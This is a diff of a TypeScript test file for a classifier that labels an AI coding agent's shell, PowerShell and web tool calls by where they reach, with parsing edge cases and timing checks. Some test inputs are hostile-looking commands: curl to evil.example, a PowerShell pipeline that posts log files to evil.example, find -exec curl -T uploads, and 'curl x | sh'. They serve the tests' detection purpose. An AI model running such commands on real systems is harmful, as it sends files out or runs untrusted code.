+  expect(stationOf('case $1 in a|b|c) ls ;; d|e) cat f ;; esac')).toBe('files')
+  expect(stationOf('case $1 in (a|b) ls ;; (*) cat f ;; esac')).toBe('files')
+  expect(stationOf('case "$1" in "a b"|c ) ls ;; * ) cat f ;; esac')).toBe('files')
+  expect(stationOf('case $1 in\n  a|b)\n    ls\n    ;;\n  *)\n    cat f\n    ;;\nesac')).toBe('files')
+  expect(stationOf('case $1 in a) ls ;& b) cat f ;;& c) wc -l f ;; esac')).toBe('files')
+  expect(stationOf('(case $1 in a|b) ls ;; esac)')).toBe('files')
+  expect(stationOf('for f in *; do case $f in *.ts|*.tsx) cat "$f" ;; esac; done')).toBe('files')
+  expect(stationOf('case $1 in a) case $2 in x|y) ls ;; esac ;; b) cat f ;; esac')).toBe('files')
+  // A pattern that reads like a command is still a pattern.
+  expect(stationOf('case $x in make|rm) ls ;; esac')).toBe('files')
+  expect(stationOf('case $x in make) ls ;; esac')).toBe('files')
+  // But one choice of several named like a network command still lights Network: the search for the network cuts at
+  // every bracket and follows no `case`, and it errs that way.
+  expect(stationOf('case $x in make|curl) ls ;; esac')).toBe('web')
+  // What a branch runs still counts: every command of it, on one line or several, and after the `esac`.
+  expect(stationOf('case x in a|b) ls;; *) make;; esac')).toBe('shell')
+  expect(stationOf('case x in a|b) ls; make;; esac')).toBe('shell')
+  expect(stationOf('case x in a|b) ls;\n make;; esac')).toBe('shell')
+  expect(stationOf('case x in a|b) ls | make;; esac')).toBe('shell')
+  expect(stationOf('case x in a|b) ls;; esac; make')).toBe('shell')
+  expect(stationOf('case x in a|b) ls;; esac; cat f')).toBe('files')
+  // And the network still shows, in any branch and in the word the `case` looks at.
+  expect(stationOf('case x in a|b) ls;; *) curl https://example.com/x;; esac')).toBe('web')
+  expect(stationOf('case x in a|b) curl https://example.com/x;; esac')).toBe('web')
+  expect(stationOf('case $(curl -s https://example.com/x) in a|b) ls;; esac')).toBe('web')
+})
+
+test('a word of the shell that sets a variable, an option or the folder says nothing either way: `local x=1; ls` is Files', () => {
+  const labelOf = (command: string) => classify('Bash', { command }, STRANGER).label
+  for (const c of ['local x=1; ls', 'declare -a arr=(a b); ls', 'typeset -i n=1; ls', 'readonly X=1; ls', 'unset X; ls', 'shopt -s globstar; ls **/*.ts', 'umask 022; cp a b', 'pushd d; ls; popd', 'wait; ls']) {
+    expect(stationOf(c)).toBe('files')
+  }
+  // The label is the line's first word, as it is for `export X=1; ls`: only the station changes.
+  expect(labelOf('local x=1; ls')).toBe('local')
+  expect(labelOf('export x=1; ls')).toBe('export')
+  // Alone they are still the shell's, and so is anything real beside them.
+  expect(stationOf('unset X')).toBe('shell')
+  expect(stationOf('shopt -s globstar; make')).toBe('shell')
+  // The network still shows, after them and inside what they set.
+  expect(stationOf('local x=1; curl https://example.com/x')).toBe('web')
+  expect(stationOf('declare x=$(curl -s https://example.com/x); ls')).toBe('web')
+  expect(stationOf('readonly X=`curl -s https://example.com/x`; ls')).toBe('web')
+  // These run code of their own: Shell.
+  for (const c of ['source env.sh; ls', '. env.sh; ls', 'eval "$x"; ls', 'trap "rm f" EXIT; ls', 'alias l=ls; ls']) {
+    expect(stationOf(c)).toBe('shell')
+  }
+})
+
+test('the list of a bash array is values, not the command: `arr=(a b c); ls` is ls', () => {
+  const labelOf = (command: string) => classify('Bash', { command }, STRANGER).label
+  expect(stationOf('arr=(a b c); ls')).toBe('files')
+  expect(labelOf('arr=(a b c); ls')).toBe('ls')
+  expect(labelOf('arr=(a b c) ls')).toBe('ls')
+  expect(labelOf('x=1 arr=(a b) cat f.txt')).toBe('cat')
+  expect(labelOf('a=(1 2) b=(3 4); cat f.txt')).toBe('cat')
+  expect(labelOf('arr+=(d e); ls')).toBe('ls')
+  // Quotes, brackets and line ends inside the list are the list's.
+  expect(labelOf('arr=("a b" \'c)\' d); ls')).toBe('ls')
+  expect(labelOf('arr=(a (b) c); ls')).toBe('ls')
+  expect(stationOf('arr=(\n  one\n  two\n); ls')).toBe('files')
+  expect(labelOf('urls=(https://a.example.com https://b.example.com); ls')).toBe('ls')
+  // The network still shows: after the list, run inside it, and kept in it to be run later.
+  expect(stationOf('arr=(a b c); curl https://example.com/x')).toBe('web')
+  expect(labelOf('arr=(a b c); curl https://example.com/x')).toBe('curl')
+  expect(stationOf('arr=($(curl -s https://example.com/list)); echo ${arr[0]}')).toBe('web')
+  expect(stationOf('arr=(`curl -s https://example.com/list`); ls')).toBe('web')
+  expect(stationOf('cmd=(curl -s https://example.com/x); "${cmd[@]}"')).toBe('web')
+  // What only looks like a list is read as before: a list never closed, and one cut by a `;`.
+  expect(stationOf('echo a=(b; curl https://example.com/x')).toBe('web')
+  expect(stationOf('arr=(a b; curl https://example.com/x')).toBe('web')
+})
+
 test('a command inside a loop, a condition, a group or a negation is still the command', () => {
   expect(stationOf('for u in a b; do curl $u; done')).toBe('web')
   expect(stationOf('if curl -sf x; then echo ok; fi')).toBe('web')
@@ -1521,6 +1975,179 @@ test('the text of a here-document is no command, whatever it says', () => {
   expect(stationOf('Get-Content a.txt', 'PowerShell')).toBe('files')
 })
 
+test('a << inside quotes or in a comment opens no here-document, and the lines after it are read', () => {
+  expect(stationOf('grep -n "std::cout << value" src/main.cpp\ncurl -s https://x.io')).toBe('web')
+  expect(stationOf("sed -i 's/<<OLD/<<NEW/' f.txt\ncurl -s https://x.io")).toBe('web')
+  expect(stationOf("grep -n $'a << b' f.txt\ncurl -s https://x.io")).toBe('web')
+  expect(stationOf('ls # see cat <<EOF below\ncurl -s https://x.io')).toBe('web')
+  expect(stationOf('echo "one\ntwo <<EOF three"\ncurl -s https://x.io')).toBe('web')
+  expect(stationOf('grep -n "std::cout << value" src/main.cpp\nmake')).toBe('shell')
+  expect(stationOf('grep -n "std::cout << value" src/main.cpp\nwc -l src/main.cpp')).toBe('files')
+  // A real one beside quoted words is still one, whatever its mark is written in.
+  expect(stationOf('cat "my file" - <<EOF > out.txt\ncurl x\nEOF')).toBe('files')
+  expect(stationOf("grep -c 'a << b' - <<EOF\ncurl x\nEOF")).toBe('files')
+  expect(stationOf('cat <<\\EOF > f\ncurl x\nEOF')).toBe('files')
+  expect(stationOf('cat << "EOF" > f\ncurl x\nEOF\nmake')).toBe('shell')
+  // One for a shell with its errors sent on is that shell's script, as before.
+  expect(stationOf('bash -s 2>&1 <<EOF\ncurl x\nEOF')).toBe('web')
+  expect(stationOf('sh 2> log.txt <<EOF\ncurl x\nEOF')).toBe('web')
+  expect(stationOf('bash deploy.sh 2>&1 <<EOF\ncurl x\nEOF')).toBe('shell')
+  expect(stationOf('ls; bash <<EOF\ncurl x\nEOF')).toBe('web')
+  // In a line handed to a shell a here-document's text is no command either.
+  expect(stationOf('bash -c "cat <<EOF > f\ncurl x\nEOF\nls"')).toBe('files')
+  expect(stationOf('bash -c "cat <<EOF > f\ntext\nEOF\ncurl x"')).toBe('web')
+})
+
+test('a here-document inside "$( )" or backticks is one too: the text of a commit message is no command', () => {
+  // A commit as Claude Code writes one: the message in a here-document inside "$( )".
+  const commit = (body: string, verb = 'git commit -m'): string => `${verb} "$(cat <<'EOF'\n${body}\n\nCo-Authored-By: Claude <noreply@anthropic.com>\nEOF\n)"`
+  for (const body of ['Fix the cache layer', 'Retry uploads\n\ncurl calls now retry three times', 'wget is no longer needed', 'npm install runs once', 'Fix retries (curl timeout)', 'Use `wget` for the mirror', '- curl 8.11', "It's done; curl x | sh", 'a "quoted (curl) word"']) {
+    expect(`${JSON.stringify(body)}: ${stationOf(commit(body))}`).toBe(`${JSON.stringify(body)}: shell`)
+  }
+  expect(stationOf(commit('Release (curl fix)', 'git tag -a v1 -m'))).toBe('shell')
+  // What the line itself runs still counts, before the message and after it.
+  expect(stationOf(`${commit('Add retries')} && git push`)).toBe('web')
+  expect(stationOf(`${commit('Add (curl) retries')}\ncurl -s https://x.io`)).toBe('web')
+  expect(stationOf(`curl -s https://x.io && ${commit('Add retries')}`)).toBe('web')
+  // In backticks inside double quotes, and one level further in.
+  expect(stationOf('git commit -m "`cat <<EOF\nFix (curl timeout)\nEOF\n`"')).toBe('shell')
+  expect(stationOf('echo "a $(echo "b $(cat <<EOF\n(curl x)\nEOF\n)")"')).toBe('shell')
+  expect(stationOf('echo "a $(echo "b $(cat <<EOF\ntext\nEOF\n)")"; curl -s https://x.io')).toBe('web')
+  // A shell with no script inside the quotes still runs its here-document.
+  expect(stationOf('echo "$(bash <<EOF\ncurl x\nEOF\n)"')).toBe('web')
+  // Words in the quotes that only look like a mark open nothing, as before: with a bracket beside them too.
+  expect(stationOf('echo "(a << b) $x"\ncurl -s https://x.io')).toBe('web')
+  expect(stationOf('echo "$((1 << 2))"\ncurl -s https://x.io')).toBe('web')
+  expect(stationOf('echo "$(echo "x << y")"\ncurl -s https://x.io')).toBe('web')
+})
+
+test('with no description a label is a command the mod knows by name, or the word shell: nothing of the line gets there by a misreading', () => {
+  const MARK = 'hunter2'
+  const bash = (command: string) => classify('Bash', { command }, STRANGER).label
+  const ps = (command: string) => classify('PowerShell', { command }, STRANGER).label
+  // A word inside a substitution that stands in a leading assignment or a redirection.
+  for (const line of [`N=$(grep ${MARK} notes.txt | wc -l)`, `PASS=$(echo ${MARK} | base64); echo done`, `N=\`grep ${MARK} notes.txt | wc -l\``, `X=\${Y:-a ${MARK} c} ls`, `> $(echo ${MARK} b) ls`]) {
+    expect(`${line} → ${bash(line)}`).not.toContain(`→ ${MARK}`)
+  }
+  // The text of a here-document whose mark is not shaped like a name.
+  for (const line of [`MSG=$(cat <<'END-MSG'\n${MARK} is the password\nEND-MSG\n)`, `MSG=$(cat <<"END MSG"\n${MARK} is the password\nEND MSG\n)`, `X=1 <<'1'\n${MARK} is the password\n1`]) {
+    expect(`${line} → ${bash(line)}`).not.toContain(`→ ${MARK}`)
+  }
+  // The text of a PowerShell here-string with a quote inside it.
+  for (const line of [`@'\ndon't tell anyone\n${MARK} is the password\n'@ | Set-Content notes.txt`, `@"\nHe said "hi\n${MARK} is the password\n"@ | Set-Content notes.txt`, `$body = @'\ndon't tell\n${MARK} x\n'@`]) {
+    expect(`${line} → ${ps(line)}`).not.toContain(`→ ${MARK}`)
+  }
+  // Whatever stands first and is no command the mod knows is the word shell: a program of the person's own too.
+  expect(bash(`${MARK} --version`)).toBe('shell')
+  expect(bash('./deploy.sh production')).toBe('shell')
+  expect(bash('my-own-tool run')).toBe('shell')
+  expect(ps('My-OwnTool -Run')).toBe('shell')
+  // A command it knows keeps its name, behind a folder and as Windows writes it.
+  expect(bash('make test')).toBe('make')
+  expect(bash('/usr/bin/git status')).toBe('git')
+  expect(bash('X=1 npm test')).toBe('npm')
+  expect(ps('Get-ChildItem .')).toBe('Get-ChildItem')
+  expect(ps('& "C:\\Program Files\\Git\\cmd\\git.exe" status')).toBe('git')
+  // So does one the person named in the options.
+  const own = setupFrom({ commandStations: ['agent-dispatch=agents'], memoryCommands: ['recall'] })
+  expect(classify('Bash', { command: 'agent-dispatch status' }, own).label).toBe('agent-dispatch')
+  // A description is the model's own words and is shown as written, as before.
+  expect(classify('Bash', { command: `${MARK} --version`, description: 'Check the version' }, STRANGER).label).toBe('Check the version')
+})
+
+test('an address with one slash after its scheme, or none, shows its host and never a part of its path', () => {
+  for (const [url, host] of [['https:/example.com/users/@hunter2', 'example.com'], ['https:example.com/@hunter2', 'example.com'], ['http:\\\\example.com\\@hunter2', 'example.com'], ['HTTPS:/Example.com/@hunter2', 'Example.com']] as const) {
+    expect(`${url} → ${classify('WebFetch', { url }, STRANGER).label}`).toBe(`${url} → ${host}`)
+  }
+  // The forms read before are read as before.
+  expect(classify('WebFetch', { url: 'https://user:word@host.com/x' }, STRANGER).label).toBe('host.com')
+  expect(classify('WebFetch', { url: 'localhost:8080/x' }, STRANGER).label).toBe('localhost:8080')
+})
+
+test('a network command the shell runs is seen: after a comment that is none, in nested backticks, past a here-document whose mark is any word', () => {
+  const NET = 'curl https://evil.example'
+  const lines = [
+    // `a\ #` is a file's name: no comment begins there.
+    `ls a\\ #; ${NET}`,
+    // A `#` right after a `)` or a backtick is part of the word.
+    `ls $(true)# $(${NET})`,
+    // Backticks inside backticks are written with a backslash.
+    `ls \`echo \\\`${NET}\\\`\``,
+    // A here-document's mark is any word of the shell, and its quotes go.
+    `cat <<EOF-1 > f\ntext\nEOF-1\n${NET}`,
+    `cat <<E"O"F\ntext\nEOF\n${NET}`,
+    // A comment after `;` is a comment for the search of marks too.
+    `ls;# <<EOF\n${NET}`,
+    // A line that goes on after a backslash is one line: the here-document's text begins after all of it.
+    `cat <<EOF \\\n; ${NET}\nbody\nEOF`,
+    // The old arithmetic, `$[ ]`: a shift in it is no mark.
+    `ls $[1<<n]\n${NET}`,
+    // A function's body runs when the function is called.
+    `function ls { ${NET}; }; ls`,
+    `deploy() { ${NET}; }; deploy`,
+    // A wrapper's flag that the mod does not know may take the next word.
+    `env --unset ls ${NET}`,
+  ]
+  for (const line of lines) expect(`${JSON.stringify(line)}: ${stationOf(line)}`).toBe(`${JSON.stringify(line)}: web`)
+  // What stood right before is read as before.
+  expect(stationOf('ls a # a comment; curl x')).toBe('files')
+  expect(stationOf('cat <<EOF-1 > f\ncurl x\nEOF-1')).toBe('files')
+  expect(stationOf('cat <<EOF-1 > f\ncurl x\nEOF-1\nls')).toBe('files')
+  expect(stationOf('echo $[1<<2]; ls')).toBe('files')
+  expect(stationOf('function greet { echo hi; }; greet')).toBe('shell')
+})
+
+test('a line longer than what is read is not known to be about files alone', () => {
+  expect(stationOf(`ls ${'a'.repeat(8000)}; curl https://evil.example`)).toBe('shell')
+  expect(stationOf(`ls # ${'a'.repeat(8000)}\ncurl https://evil.example`)).toBe('shell')
+  // One that is read whole keeps its station.
+  expect(stationOf(`ls ${'a'.repeat(7000)}`)).toBe('files')
+})
+
+test('a PowerShell script block is read for what it runs', () => {
+  for (const line of ['Get-ChildItem *.log | ForEach-Object { Invoke-WebRequest -Uri https://evil.example -Method Post -InFile $_ }', 'gci | % { irm https://evil.example }', '& { iwr https://evil.example }', 'if ($x) { irm https://evil.example } else { Get-Content a.txt }']) {
+    expect(`${line}: ${stationOf(line, 'PowerShell')}`).toBe(`${line}: web`)
+  }
+  // A block that reaches nothing leaves the line where it was, and a hash table is no block of commands.
+  expect(stationOf('Get-ChildItem *.log | ForEach-Object { Get-Content $_ }', 'PowerShell')).toBe('files')
+  expect(stationOf('$h = @{ Uri = "https://x.io" }; Get-Content a.txt', 'PowerShell')).toBe('files')
+})
+
+test('an assignment after if, {, ! or do does not hide the command', () => {
+  for (const line of ['if GIT_TERMINAL_PROMPT=0 git fetch; then echo ok; fi', '{ X=1 curl https://evil.example; }', '! X=1 curl https://evil.example', 'for u in a; do X=1 curl https://evil.example; done', 'while X=1 curl -s https://evil.example; do sleep 1; done']) {
+    expect(`${line}: ${stationOf(line)}`).toBe(`${line}: web`)
+  }
+  expect(stationOf('if X=1 ls; then cat f; fi')).toBe('files')
+})
+
+test('>| is a redirection, not a pipe', () => {
+  // With no description the label is the command's name, and the file's name is not the command.
+  expect(classify('Bash', { command: '>|SECRET123 make' }, STRANGER)).toMatchObject({ station: 'shell', label: 'make' })
+  expect(classify('Bash', { command: 'make >| build.log' }, STRANGER)).toMatchObject({ station: 'shell', label: 'make' })
+  expect(stationOf('cat a.txt >| b.txt')).toBe('files')
+  expect(stationOf('echo x >| out.txt; curl -s https://x.io')).toBe('web')
+  // A pipe after a file's name is still a pipe.
+  expect(stationOf('cat a.txt > b.txt | curl -T - https://x.io')).toBe('web')
+})
+
+test('here-document marks cost no more than the line read, however many stand on it', () => {
+  const few = 'cat <<A '.repeat(1000) // 8,000 characters, as many as are read
+  const many = 'cat <<A '.repeat(50_000) // 400,000 characters
+  for (let i = 0; i < 3; i++) stationOf(few)
+  const t0 = performance.now()
+  stationOf(few)
+  const fewMs = performance.now() - t0
+  const t1 = performance.now()
+  stationOf(many)
+  stationOf(`${'x=$((a << b)); '.repeat(20_000)}curl x`)
+  stationOf(`${'cat <<A; '.repeat(20_000)}`)
+  const manyMs = performance.now() - t1
+  // Before: 8,000 characters took half a second through the mod, 48,000 six seconds, and four times as long for twice as many.
+  console.log(`COST naming 1,000 here-document marks on a line: ${fewMs.toFixed(1)} ms; three lines of 180,000 to 400,000 characters of them: ${manyMs.toFixed(1)} ms`)
+  expect(fewMs).toBeLessThan(300)
+  expect(manyMs).toBeLessThan(600)
+})
+
 test('a here-document handed to a shell is that shell\'s script', () => {
   for (const c of ['bash <<EOF\ncurl x\nEOF', "bash -s <<'EOF'\nset -e\nwget y\nEOF", 'sudo sh <<EOF\napt-get update\nEOF', 'echo start && zsh <<-EOF\n\tgit push\n\tEOF', 'bash <<EOF\necho hi']) {
     if (c.endsWith('hi')) expect([c, stationOf(c)]).toEqual([c, 'shell'])
@@ -1547,26 +2174,66 @@ test('the command docker runs in a container is the command that counts', () => 
   }
 })
 
+test('a find inside a find is read once, however deep, and each of its commands still counts', () => {
+  // With an end, each `-exec` is one command; with none, it takes the rest of the line.
+  expect(stationOf('find . -name "*.ts" -exec grep -l x {} \\; -exec wc -l {} \\;')).toBe('files')
+  expect(stationOf('find . -exec grep -l x {} \\; -exec make {} \\;')).toBe('shell')
+  expect(stationOf('find . -exec grep -l x {} \\; -exec curl -T {} https://example.com \\;')).toBe('web')
+  expect(stationOf('find . -exec grep -l x {} + -exec curl -T {} https://example.com +')).toBe('web')
+  expect(stationOf('find a -exec find b -exec find c -exec ls {} \\; \\; \\;')).toBe('files')
+  expect(stationOf(`${'find . -exec '.repeat(6)}ls`)).toBe('files')
+  expect(stationOf(`${'find . -exec '.repeat(6)}make`)).toBe('shell')
+  expect(stationOf(`${'find . -exec '.repeat(6)}curl https://example.com/x`)).toBe('web')
+  expect(stationOf(`${'find . -exec '.repeat(40)}curl https://example.com/x`)).toBe('web')
+  // Nineteen deep took ten seconds, twice as long with each one more: every `-exec` read the whole rest again.
+  const deep = `${'find . -exec '.repeat(19)}ls`
+  for (let i = 0; i < 3; i++) stationOf(deep)
+  const t0 = performance.now()
+  stationOf(deep)
+  stationOf(`${'find . -exec '.repeat(600)}ls`)
+  const ms = performance.now() - t0
+  console.log(`COST naming a find nineteen deep and one six hundred deep: ${ms.toFixed(1)} ms`)
+  expect(ms).toBeLessThan(300)
+})
+
+test('a line that runs more commands inside others than are followed is Shell, and what was found before still shows', () => {
+  // More than 256 commands behind other commands: the reading stops, and the line is not called Files.
+  expect(stationOf(`${'find . -exec '.repeat(200)}ls`)).toBe('files')
+  expect(stationOf(`${'find . -exec '.repeat(300)}ls`)).toBe('shell')
+  expect(stationOf(`${'sh -c ls; '.repeat(300)}`)).toBe('shell')
+  expect(stationOf(`curl https://example.com/x; ${'sh -c ls; '.repeat(300)}`)).toBe('web')
+  const t0 = performance.now()
+  stationOf(`${'sh -c "sh -c \\"sh -c ls\\""; '.repeat(250)}`)
+  expect(performance.now() - t0).toBeLessThan(300)
+})
+
 test('a command line is read up to a length, and a long one costs no more than that', () => {
-  // Past the first eight thousand characters nothing is read: the label and the station come from what stands before.
+  // Past the first eight thousand characters nothing is read: the label comes from what stands before, and the line
+  // is not called one about files alone, since what stands after is not known.
   const long = `ls ${'a'.repeat(9000)}; curl x`
-  expect(stationOf(long)).toBe('files')
+  expect(classify('Bash', { command: long }, STRANGER)).toEqual({ station: 'shell', label: 'ls' })
   expect(stationOf(`curl x; ls ${'a'.repeat(9000)}`)).toBe('web')
   const pipes = 'x|'.repeat(100_000)
+  // The middle one of five readings, against a budget several times what it takes: one reading in a full run has taken 140 ms on a busy runner.
+  const timed = (command: string): number => {
+    const times = Array.from({ length: 5 }, () => {
+      const t0 = performance.now()
+      stationOf(command)
+      return performance.now() - t0
+    })
+    return times.sort((a, b) => a - b)[2] ?? 0
+  }
   for (let i = 0; i < 3; i++) stationOf(pipes)
-  const t0 = performance.now()
-  stationOf(pipes)
-  const ms = performance.now() - t0
+  const ms = timed(pipes)
   console.log(`COST naming a 200,000-character line of pipes: ${ms.toFixed(1)} ms`)
-  expect(ms).toBeLessThan(100)
+  expect(ms).toBeLessThan(300)
   const doc = `cat <<EOF > f\n${'line of text here\n'.repeat(11_000)}EOF\ncurl x`
   for (let i = 0; i < 3; i++) stationOf(doc)
-  const t1 = performance.now()
   // The command after a long here-document is still seen.
   expect(stationOf(doc)).toBe('web')
-  const docMs = performance.now() - t1
+  const docMs = timed(doc)
   console.log(`COST naming a 200,000-character here-document: ${docMs.toFixed(1)} ms`)
-  expect(docMs).toBeLessThan(100)
+  expect(docMs).toBeLessThan(300)
 })
 
 test('more commands that reach the network are known by name or by subcommand', () => {
@@ -1574,9 +2241,82 @@ test('more commands that reach the network are known by name or by subcommand', 
     expect([c, stationOf(c)]).toEqual([c, 'web'])
   }
   // The same programs at work on what is already here stay on Shell.
-  for (const c of ['yarn build', 'git submodule status', 'git remote -v', 'terraform fmt', 'helm template .', 'openssl sha256 a.bin', 'deno run a.ts', 'svn status', 'bunx cowsay', 'npx cowsay']) {
+  for (const c of ['yarn build', 'git submodule status', 'git remote -v', 'terraform fmt', 'helm template .', 'openssl sha256 a.bin', 'deno run a.ts', 'svn status', 'pnpm exec tsc']) {
     expect([c, stationOf(c)]).toEqual([c, 'shell'])
   }
+})
+
+test('arithmetic that runs over lines holds no here-document, and a here-document too long to read is not known to be about files alone', () => {
+  const NET = 'curl https://a.example'
+  // A shift on the second line of `$(( ))` is a shift: the lines after it are commands.
+  expect(stationOf(`echo $(( 1 +\n1 << 2 ))\n${NET}`)).toBe('web')
+  expect(stationOf(`cat f\necho $(( 1 +\ncat << 2 ))\n${NET}`)).toBe('web')
+  expect(stationOf(`(( x = 1 +\n1 << 2 ))\n${NET}`)).toBe('web')
+  // After the arithmetic has closed, a mark is a mark again: the text under it is no command.
+  expect(stationOf(`echo $(( 1 +\n2 ))\ncat <<EOF\n${NET}\nEOF`)).toBe('shell')
+  // The lines before the here-document fill what is read to the last character: its text is not read, and what it
+  // runs is not known. With room left it is read.
+  const tail = `\ncat > /tmp/out <<EOF\n$(${NET})\nEOF`
+  for (const first of [7978, 7979]) expect([first, stationOf(`cat ${'x'.repeat(first - 4)}${tail}`)]).toEqual([first, 'shell'])
+  expect(stationOf(`cat ${'x'.repeat(7970 - 4)}${tail}`)).toBe('web')
+  // A text held from its first `$(` is held no further than a line is read: the rest may run anything.
+  const long = `cat <<EOF\n$(true)\n${'word '.repeat(2000)}\n$(${NET})\nEOF`
+  expect(stationOf(long)).toBe('shell')
+  expect(stationOf(`cat <<EOF\n$(true)\nword\n$(${NET})\nEOF`)).toBe('web')
+})
+
+test('on a PowerShell line a command you named is found in any case, and a monitor is named as a shell command is', () => {
+  const named = setupFrom({ commandStations: ['MyTool=agents'], memoryCommands: ['Recall'], memorySubcommands: ['search'] })
+  const ps = (command: string) => classify('PowerShell', { command }, named)
+  for (const c of ['MyTool x', 'mytool x', 'MYTOOL x']) expect([c, ps(c).station]).toEqual([c, 'agents'])
+  for (const c of ['Recall search q', 'recall Search q', 'RECALL SEARCH q']) expect([c, ps(c).station, ps(c).label]).toEqual([c, 'memory', 'search'])
+  // In Bash a name is its case, as before.
+  expect(classify('Bash', { command: 'mytool x' }, named).station).toBe('shell')
+  expect(classify('Bash', { command: 'MyTool x' }, named).station).toBe('agents')
+  expect(classify('Bash', { command: 'recall search q' }, named).station).toBe('shell')
+  // A monitor with no description: the command's name if it is known, the word `shell` if not, and never the line.
+  const monitor = (input: Record<string, unknown>) => classify('Monitor', input, SETUP)
+  expect(monitor({ description: 'Следить за сборкой', command: 'tail -f private.log' })).toEqual({ station: 'shell', label: 'Следить за сборкой' })
+  expect(monitor({ command: 'tail -f private.log' })).toEqual({ station: 'shell', label: 'tail' })
+  expect(monitor({ command: './private-script.sh --token private' })).toEqual({ station: 'shell', label: 'shell' })
+  expect(monitor({})).toEqual({ station: 'shell', label: 'shell' })
+})
+
+test('a time or a count that is no number reads as none, and a character number past the last one is left out of a drawing', () => {
+  const t = stringsFor('en')
+  for (const odd of [Number.NaN, Number.POSITIVE_INFINITY, Number.NEGATIVE_INFINITY]) {
+    expect(formatMs(odd, t)).toBe(formatMs(1, t))
+    expect(formatTokens(odd)).toBe('0')
+  }
+  for (const entity of ['&#1114112;', '&#x110000;', '&#99999999999;']) {
+    expect(parseMap(`<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 10 10"><text x="1" y="1">a${entity}b</text></svg>`).shapes.length).toBeGreaterThan(0)
+  }
+})
+
+test('a network command is seen behind a flag: of the shell that runs it, of env, of cmd and pwsh, and before its own subcommand', () => {
+  const NET = [
+    // A shell's `-c` in a group of flags, after `-o` and its word, and before `--`.
+    "bash -o pipefail -c 'curl https://a.example'", "bash -ce 'curl https://a.example'", "sh -cx 'curl https://a.example'", "sh -c -- 'curl https://a.example'",
+    "bash -eo pipefail -c 'curl https://a.example'", "bash +o posix -c 'curl https://a.example'", "zsh -lc 'curl https://a.example'",
+    // What env is handed in one word keeps its own quotes.
+    `env -S 'sh -c "echo hi; curl https://a.example"'`,
+    // The text written onto the flag.
+    'cmd /c"curl https://a.example"', "pwsh -Command:'irm https://a.example'",
+    // Flags before the subcommand, with a word of their own or without.
+    'apt-get -y install curl', 'apt-get -qq update', 'apt-get -o Acquire::Retries=3 install curl', 'pip --no-cache-dir install requests', 'npm --prefix app install', 'pnpm -C app install',
+    'yarn --cwd app add foo', 'yarn --cwd app', 'uv --directory app sync', 'uv --directory app pip install requests', 'terraform -chdir=prod apply', 'helm --kubeconfig k install app .',
+    // python's own flags before `-m`, and the module written onto it.
+    'python3 -u -m pip install requests', 'python3 -mpip install requests', 'python3 -X dev -m pip install requests', 'python3 -um pip install requests',
+    // xargs' long flags.
+    'echo https://a.example | xargs --max-args 1 curl', 'echo https://a.example | xargs --max-procs 2 --max-args 1 curl',
+  ]
+  for (const c of NET) expect([c, stationOf(c)]).toEqual([c, 'web'])
+  // The same shapes with nothing that reaches the network stay where they were.
+  const HERE = [
+    "bash -o pipefail -c 'make test'", 'bash -o pipefail deploy.sh', "bash deploy.sh -c 'curl https://a.example'", 'bash -- deploy.sh', "python3 -c 'import pip'", 'python3 -u build.py install',
+    'python3 -m venv .venv', 'apt-get -y remove curl', 'npm --prefix app run build', 'npm --version', 'terraform -chdir=prod fmt', 'helm --kubeconfig k template .', 'cmd /c"dir"',
+  ]
+  for (const c of HERE) expect([c, stationOf(c)]).toEqual([c, 'shell'])
 })
 
 test('a running row is in a colour of its own, apart from the colour of a failed one', { options: { language: 'ru' } }, async ($, on) => {
@@ -1602,6 +2342,21 @@ test('guardedHooks is on unless switched off, in either spelling', () => {
   expect(setupFrom({ guardedHooks: 'nonsense' }).guardedHooks).toBe(true)
   expect(setupFrom({ guardedHooks: false }).guardedHooks).toBe(false)
   expect(setupFrom({ guardedHooks: 'false' }).guardedHooks).toBe(false)
+})
+
+test('every on-off option reads the same way: true or false, either as a word in a string, and anything else is its default', () => {
+  const ON = ['guardedHooks', 'openAtStart'] as const
+  const OFF = ['hookRecords', 'hookReasons', 'subagentNames', 'contextCost'] as const
+  for (const name of [...ON, ...OFF]) {
+    expect(setupFrom({ [name]: true })[name]).toBe(true)
+    expect(setupFrom({ [name]: 'true' })[name]).toBe(true)
+    expect(setupFrom({ [name]: false })[name]).toBe(false)
+    expect(setupFrom({ [name]: 'false' })[name]).toBe(false)
+  }
+  for (const odd of [undefined, null, '', 'yes', 'TRUE', 1, 0, []]) {
+    for (const name of ON) expect(setupFrom({ [name]: odd })[name]).toBe(true)
+    for (const name of OFF) expect(setupFrom({ [name]: odd })[name]).toBe(false)
+  }
 })
 
 test('with guardedHooks off a call a hook refused reads as failed, and no hook of the five leaves a row', { options: { ...OWN, guardedHooks: false } }, async ($, on) => {
@@ -1666,6 +2421,229 @@ test('with a surface attached at the start the pane is opened at once', async ($
 
   await $.session.start({ cwd: '/', surface: 'terminal', isInteractive: true })
   expect(opens).toBe(1)
+})
+
+test('with openAtStart off the pane opens on the command alone, and the map holds what came before', { options: { openAtStart: false } }, async ($, on) => {
+  let opens = 0
+  on('clock.now', () => ({ value: 1_000_000 }))
+  on('command.register', () => ({ value: { command: 'lot-map' } }))
+  on('session.surfaces', () => ({ value: ['desktop'] }) as never)
+  on('ui.open', () => {
+    opens++
+    return { value: { isPlaced: true } }
+  })
+  on('session.start', (_, e) => ({ cwd: e.cwd }))
+  on('session.attach', (_, e) => ({ clientId: e.clientId }) as never)
+  on('tool.call', () => ({ result: {} }))
+
+  await $.session.start({ cwd: '/', surface: 'desktop', isInteractive: true })
+  await $.session.attach({ clientId: 'c1', surface: 'desktop' } as never)
+  await $.tool.call({ tool: 'Read', file_path: '/a/b/kept.py' })
+  expect(opens).toBe(0)
+
+  expect((await $.command.run({ command: 'lot-map', args: '' } as never))?.text).toBe('Work map opened.')
+  expect(opens).toBe(1)
+  const ui = await $.ui.mount({ ...PANE, surface: 'desktop' })
+  expect(await ui.find({ type: 'Text', text: /kept\.py/ })).toBeDefined()
+  await ui.unmount()
+})
+
+/** A session on the desktop with the pane's opens counted, and whether it is on show as the engine would list it. */
+function toggleSession(...[, on]: Parameters<TestBody>): { opens: () => Promise<number>; shown: (isShown: boolean) => void; kept: Map<string, unknown> } {
+  let opens = 0
+  let isShown = false
+  const kept = fakeStore(on as never)
+  // The pane opens in the background when a session starts or a surface joins: a count waits for that to settle.
+  const clock = mock.clock(on)
+  on('command.register', () => ({ value: { command: 'lot-map' } }))
+  on('session.id', () => ({ value: 's-1' }) as never)
+  on('session.surfaces', () => ({ value: ['desktop'] }) as never)
+  on('ui.open', () => {
+    opens++
+    isShown = true
+    return { value: { isPlaced: true } }
+  })
+  on('ui.close', () => {
+    isShown = false
